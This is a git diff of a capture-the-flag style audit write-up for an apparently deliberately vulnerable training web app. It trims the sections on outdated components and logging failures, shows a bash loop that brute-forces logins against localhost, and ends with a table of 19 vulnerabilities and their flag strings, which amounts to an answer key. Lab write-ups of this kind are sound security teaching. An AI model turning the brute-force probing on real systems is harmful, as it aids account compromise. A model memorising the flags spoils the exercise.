-Running stdlib `xml.etree` instead of `defusedxml` is precisely the outdated/misused-component condition that makes the **XXE (vuln #7)** possible; FastAPI `0.104`, uvicorn `0.24.0` and PocketBase `0.22.4` are all outdated releases with published advisories.
+Running stdlib `xml.etree` instead of `defusedxml` is the component condition
+that makes the XXE (vuln #7) possible. FastAPI `0.104`, uvicorn `0.24.0`, and
+PocketBase `0.22.4` are outdated releases with published advisories.
 
-- **Impact:** the disabled/old components are the *root cause* of exploitable bugs (XXE) and expose the app to known CVEs in the pinned versions.
-- **Remediation:** re-enable `defusedxml` (or `lxml` with entity resolution off); keep dependencies patched and pinned to maintained versions; don't advertise versions in headers.
-- *No flag (root-cause / explain-only weakness).*
+- No flag.
 
 ## Nineteenth vulnerability -- Security Logging & Monitoring Failures (OWASP A09)
 
 > ### [Read the full breach write-up — exploit, impact & remediation →](19-logging-monitoring-failures/explanation.md)
 
-There is no meaningful logging, alerting, or anti-automation, and the "telemetry" is admitted to be fake:
+There is no meaningful logging, alerting, or anti-automation. The telemetry
+endpoint stores nothing useful:
 
 ```bash
 # 6 wrong logins in a row — no lockout, no captcha, no throttling
@@ -553,7 +549,7 @@ for i in 1 2 3 4 5 6; do
        -X POST --data-urlencode username=jdoe --data-urlencode password=wrong$i
 done      # -> 302, 302, 302, 302, 302, 302
 
-# "telemetry" accepts anything and stores nothing useful
+# telemetry accepts anything and stores nothing useful
 curl -s http://localhost:4942/api/telemetry/heartbeat -X POST \
      -H 'Content-Type: application/json' -d '{"ts":0,"page":"x","ua":"x"}'
 # {"status":"ok","ts":...}
@@ -564,11 +560,12 @@ curl -s http://localhost:4942/api/telemetry/heartbeat -X POST \
 v1.3.6 — wil — "added telemetry" (it's just a console.log)
 ```
 
-During this whole audit — hundreds of requests, credential guessing, session forgery, XSS against the moderation bot, full DB dumps — nothing was rate-limited, blocked, or (observably) alerted on. Additionally the PocketBase request log (`/api/logs`) is readable once the admin console is reached, i.e. logs exist but are exposed rather than monitored.
+During the audit, requests covering credential guessing, session forgery, XSS
+against the moderation bot, and database dumps were not rate-limited or
+blocked. The PocketBase request log (`/api/logs`) is readable once the admin
+console is reached.
 
-- **Impact:** attacks (brute force, enumeration, injection) can run indefinitely and undetected; no forensic trail is acted upon.
-- **Remediation:** real server-side logging of security events, alerting/anomaly detection, login rate-limiting + lockout/captcha, and access control on log data.
-- *No flag (explain-only weakness).*
+- No flag.
 
 ---
 
@@ -579,12 +576,12 @@ During this whole audit — hundreds of requests, credential guessing, session f
 | [1](#first-vulnerability----bac-broken-access-control) | Broken Access Control / IDOR | `FLAG{1d0r_ur_pr0f1l3_1s_m1n3}` |
 | [2](#second-vulnerability----file-upload-via-account-takeover-student-account) | Unrestricted File Upload | `FLAG{unr3str1ct3d_upl0ad_g0_brrr}` |
 | [3](#third-vulnerability----stored-xss-cross-site-scripting) | Stored XSS (moderation bot) | `FLAG{xss_st0r3d_1s_n0t_4_f34tur3_w1l}` |
-| [4](#fourth-vulnerability-----insecure-password-reset) | Insecure Password Reset (md5 token) | `FLAG{r3s3t_t0k3n_w4s_just_md5_lol}` |
+| [4](#fourth-vulnerability----insecure-password-reset) | Insecure Password Reset (md5 token) | `FLAG{r3s3t_t0k3n_w4s_just_md5_lol}` |
 | [5](#fifth-vulnerability----hidden-api-endpoint) | Hidden API / BOLA (`/api/grades`) | `FLAG{md5_1s_4_n4m3pl4t3_n0t_4_l0ck}` |
 | [6](#sixth-vulnerability----mass-assignment) | Mass Assignment (role → cadet) | `FLAG{just_p4tch_y0ur_0wn_r0l3_lol}` |
 | [7](#seventh-vulnerability----xxe-leading-to-ssrf) | XXE → SSRF (`/internal/config`) | `FLAG{d3fus3dxml_n3xt_spr1nt_pr0m1s3}` |
 | [8](#eighth-vulnerability----privilege-escalation-via-pocketbase) | Privilege Escalation via PocketBase | `FLAG{th3_und3rsc0r3_sl4sh_kn0ws_th3_w4y}` |
-| [9](#ninth-vulnerability----local-file-inclusion-or-known-as-lfi) | LFI / Path Traversal | `FLAG{d0t_d0t_sl4sh_4ll_th3_w4y_d0wn}` |
+| [9](#ninth-vulnerability----local-file-inclusion-lfi) | LFI / Path Traversal | `FLAG{d0t_d0t_sl4sh_4ll_th3_w4y_d0wn}` |
 | [10](#tenth-vulnerability----csrf-cross-site-request-forgery) | CSRF — no Origin/Referer validation (`/profile/me/settings`) | `FLAG{csrf_4ny_0r1g1n_1s_w3lc0m3}` |
 | [11](#eleventh-vulnerability----reflected-xss-newsletter) | Reflected XSS (Newsletter) | — (no flag) |
 | [12](#twelfth-vulnerability----open-redirect) | Open Redirect | — (no flag) |
@@ -595,5 +592,3 @@ During this whole audit — hundreds of requests, credential guessing, session f
 | [17](#seventeenth-vulnerability----security-misconfiguration-verbose-headers-non-httponly-cookie-exposed-admin-console) | Security misconfiguration (headers / cookie / admin console) | — (no flag) |
 | [18](#eighteenth-vulnerability----vulnerable--outdated-components-owasp-a06) | Vulnerable & outdated components (A06 — defusedxml disabled) | — (no flag) |
 | [19](#nineteenth-vulnerability----security-logging--monitoring-failures-owasp-a09) | Security logging & monitoring failures (A09 — fake telemetry, no rate-limit) | — (no flag) |
-
-So in the end i got **10 flags** (6 mandatory + 4 bonus) and explained **19 vulnerabilities** (10 mandatory + 9 bonus), which matches the subject's own stated total of 19 vulns on the platform exactly. The subject only requires explaining 10 of them for mandatory + 5 more for bonus (15 minimum), so 19 clears that with room to spare on its own.
